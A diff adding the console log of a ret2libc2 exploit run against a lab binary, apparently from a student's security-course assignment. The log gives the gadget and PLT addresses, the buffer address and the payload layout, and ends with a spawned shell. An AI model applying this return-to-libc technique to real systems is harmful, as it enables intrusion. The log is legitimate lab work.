@@ -1,0 +1,10 @@
+[*] 目标 attachments/ret2libc2
+[*] 防护 arch=i386 NX=on PIE=False Canary=False RELRO=Partial
+[*] Loaded 9 cached gadgets for '/mnt/e/文档/作业/软件与系统安全2026秋/实验2/楼云韬_202628013229010_EX2A/楼云韬_202628013229010_ex2A_src/attachments/ret2libc2'
+[*] gadget pop_ebx    pop ebx ; ret                0x804843d
+[*] gets@plt = 0x8048460，system@plt = 0x8048490，buf2 = 0x804a080
+[*] payload 136 字节，随后再送一行 "/bin/sh" 给 gets
+[x] Starting local process '/mnt/e/文档/作业/软件与系统安全2026秋/实验2/楼云韬_202628013229010_EX2A/楼云韬_202628013229010_ex2A_src/attachments/ret2libc2'
+[+] Starting local process '/mnt/e/文档/作业/软件与系统安全2026秋/实验2/楼云韬_202628013229010_EX2A/楼云韬_202628013229010_ex2A_src/attachments/ret2libc2': pid 469
+[*] Stopped process '/mnt/e/文档/作业/软件与系统安全2026秋/实验2/楼云韬_202628013229010_EX2A/楼云韬_202628013229010_ex2A_src/attachments/ret2libc2' (pid 469)
+[+] ret2libc2 利用成功，shell 中 id -un = venus，uid = 1000
